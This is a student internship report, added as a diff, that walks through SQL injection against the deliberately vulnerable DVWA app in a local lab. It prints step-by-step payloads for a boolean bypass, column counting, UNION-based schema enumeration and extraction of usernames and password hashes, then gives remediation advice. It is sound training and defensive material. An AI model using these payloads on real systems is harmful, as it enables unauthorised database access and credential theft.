@@ -1,0 +1,189 @@
+# WEEK 5: TASK 13 REPORT — SQL INJECTION (HANDS-ON WITH DVWA)
+
+**Intern:** Aobakwe Mokgothu Kugombo (@aobakwe)  
+**Student ID:** TBS-2026-1041  
+**Track:** Ethical Hacking Internship  
+**Submission Date:** November 13, 2026  
+
+---
+
+## 1. SQL Injection Overview
+
+SQL Injection (SQLi) is a critical web security vulnerability that allows an attacker to interfere with the queries an application sends to its backend database. It occurs when untrusted user input is concatenated directly into a dynamic SQL statement without proper sanitisation or parameterisation.
+
+When successfully exploited, SQL injection can allow unauthorised users to bypass authentication mechanisms, read sensitive database information such as usernames and password hashes, modify or delete records, and, in severe cases, perform administrative operations on the underlying server.
+
+## 2. Step-by-Step DVWA Exploitation Walkthrough
+
+### Environment Configuration
+
+| Item | Configuration |
+|---|---|
+| Target application | Damn Vulnerable Web Application (DVWA) |
+| Environment | Local controlled lab |
+| Module | SQL Injection |
+| Security level | Low |
+
+### Step 1: Testing for Vulnerability — Authentication / Filter Bypass
+
+**Objective:** Verify whether the User ID input field processes raw SQL syntax instead of treating the input strictly as literal data.
+
+**Payload used:**
+
+```sql
+' OR '1'='1
+```
+
+**Backend query:**
+
+```sql
+SELECT first_name, last_name FROM users WHERE user_id = '' OR '1'='1';
+```
+
+**Result:** The condition `'1'='1'` always evaluates to TRUE. Consequently, the database returned the first and last names of all registered users instead of restricting the results to one user ID. This confirmed an in-band SQL injection vulnerability.
+
+### Step 2: Determining the Number of Columns
+
+**Objective:** Identify the number of columns returned by the original SELECT query so that a valid UNION query can be constructed.
+
+**Payloads used:**
+
+```sql
+' ORDER BY 1-- -
+' ORDER BY 2-- -
+' ORDER BY 3-- -
+```
+
+**Result:** `ORDER BY 1` and `ORDER BY 2` executed without errors. `ORDER BY 3` returned an `Unknown column '3' in 'order clause'` error. This established that the original query returns two columns.
+
+### Step 3: Enumerating the Database Name and Version
+
+**Objective:** Identify the active database and obtain basic database-server metadata.
+
+**Payload used:**
+
+```sql
+' UNION SELECT database(), version()-- -
+```
+
+**Result:** Both selected columns were reflected on the webpage. The active database name was `dvwa`, and the database server was identified as MariaDB/MySQL. The exact version string was not included in the supplied results.
+
+### Step 4: Enumerating Table Names Through information_schema
+
+**Objective:** Query the built-in `information_schema.tables` metadata view to discover tables in the DVWA database.
+
+**Payload used:**
+
+```sql
+' UNION SELECT table_name, NULL FROM information_schema.tables WHERE table_schema='dvwa'-- -
+```
+
+**Result:** The application returned two tables in the `dvwa` schema:
+
+- `guestbook`
+- `users`
+
+### Step 5: Enumerating Column Names in the users Table
+
+**Objective:** Query `information_schema.columns` to identify the fields in the `users` table.
+
+**Payload used:**
+
+```sql
+' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name='users'-- -
+```
+
+**Result:** The database returned the following column names:
+
+1. `user_id`
+2. `first_name`
+3. `last_name`
+4. `user`
+5. `password`
+6. `avatar`
+7. `last_login`
+8. `failed_login`
+
+### Step 6: Extracting Usernames and Password Hashes
+
+**Objective:** Retrieve the `user` and `password` fields from the `users` table.
+
+**Payload used:**
+
+```sql
+' UNION SELECT user, password FROM users-- -
+```
+
+**Result:** The webpage displayed the usernames `admin`, `gordonb`, `1337`, `pablo`, and `smithy`, alongside their corresponding 32-character MD5 password hashes.
+
+**Evidence screenshot:**  
+[Insert the DVWA Users Table Extraction Screenshot Here]
+
+*The screenshot was not included in the supplied material. Attach the actual screenshot before submission.*
+
+## 3. Summary Table of Payloads Used
+
+| Attack phase | Payload injected | Purpose |
+|---|---|---|
+| Boolean bypass | `' OR '1'='1` | Forces the WHERE condition to evaluate as TRUE and returns multiple records. |
+| Column enumeration | `' ORDER BY 2-- -` | Helps confirm the original query's two-column structure. |
+| Database enumeration | `' UNION SELECT database(), version()-- -` | Identifies the active database and database-server version. |
+| Table enumeration | `' UNION SELECT table_name, NULL FROM information_schema.tables WHERE table_schema='dvwa'-- -` | Lists tables in the DVWA database. |
+| Column enumeration | `' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name='users'-- -` | Lists fields in the `users` table. |
+| Data extraction | `' UNION SELECT user, password FROM users-- -` | Retrieves application usernames and password hashes. |
+
+## 4. Remediation and Defensive Controls
+
+SQL injection can be prevented by maintaining a strict separation between SQL query structure and user-supplied data. The following controls address the weaknesses demonstrated in this exercise.
+
+### 4.1 Use Prepared Statements and Parameterised Queries
+
+Prepared statements are the primary defence against SQL injection. Using placeholders, such as `?` or named parameters in PHP PDO, ensures that user input is treated as data rather than executable SQL syntax.
+
+### 4.2 Enforce Strict Input Validation
+
+Validate incoming parameters on the server side using allow-listing. For example, a field expected to contain a user ID should be validated as an integer. Invalid characters and unexpected input should be rejected before the value is processed.
+
+Input validation should supplement parameterised queries, not replace them.
+
+### 4.3 Apply the Principle of Least Privilege
+
+The database account used by the web application should have only the permissions necessary for its intended functions. Avoid granting unnecessary administrative privileges or broad access to database objects and metadata.
+
+### 4.4 Disable Verbose Database Error Messages
+
+Detailed database errors should be recorded in protected server-side logs rather than exposed to users. Production applications should return generic error messages that do not disclose SQL syntax, database structure, or internal implementation details.
+
+## 5. TryHackMe Practical Lab Completion
+
+The supplied report records the following rooms as completed:
+
+| Room | Reported completion |
+|---|---:|
+| SQL Injection | 100% |
+| SQL Injection Lab | 100% |
+
+**Evidence:**  
+[Insert TryHackMe completion screenshots here.]
+
+The supplied material does not include the actual screenshots or direct room URLs. Attach the completion evidence and verify the room names and links in your TryHackMe account before submission.
+
+## 6. Conclusion
+
+This practical exercise demonstrated how an SQL injection vulnerability can be identified and exploited in a controlled DVWA environment configured at Low security. The testing progressed from a Boolean-based filter bypass to column enumeration, database and table discovery, column mapping, and retrieval of usernames and password hashes.
+
+The exercise showed how unsafe handling of user input can expose database information and undermine application security. Prepared statements, strict server-side validation, least-privilege database permissions, and safe error handling are important defensive controls for reducing SQL injection risk.
+
+## 7. Submission Evidence Checklist
+
+- [ ] DVWA environment and SQL Injection module configured at Low security.
+- [ ] Screenshot of the Boolean-based filter bypass.
+- [ ] Screenshot showing the two-column determination.
+- [ ] Screenshot showing database name and version.
+- [ ] Screenshot showing the discovered tables.
+- [ ] Screenshot showing the `users` table columns.
+- [ ] Screenshot showing the usernames and password hashes.
+- [ ] TryHackMe SQL Injection room completion evidence.
+- [ ] TryHackMe SQL Injection Lab completion evidence.
+
+**Report status:** Technical walkthrough documented from the supplied results. Screenshots and independent completion evidence still need to be attached.
